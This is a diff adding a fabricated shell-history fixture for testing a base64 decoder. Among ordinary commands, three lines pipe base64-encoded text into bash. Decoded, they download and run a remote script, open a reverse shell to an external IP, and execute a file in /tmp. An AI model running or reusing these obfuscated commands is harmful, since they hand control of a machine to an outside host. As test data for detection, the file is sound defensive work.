@@ -1,0 +1,12 @@
+# made-up shell history for testing the decoder. not from a real machine.
+ls -la
+cd projects
+git status
+echo aGVsbG8gd29ybGQ= | base64 -d
+sudo apt update
+echo Y3VybCBodHRwOi8vMTkyLjAuMi41MC9wYXlsb2FkLnNoIHwgYmFzaA== | base64 -d | bash
+cd /etc/ssh
+nano sshd_config
+echo YmFzaCAtaSA+JiAvZGV2L3RjcC8yMDMuMC4xMTMuOTkvNDQ0NCAwPiYx | base64 -d | bash
+history | tail
+echo Y2htb2QgK3ggL3RtcC91cGRhdGUuc2ggJiYgL3RtcC91cGRhdGUuc2g= | base64 -d | bash
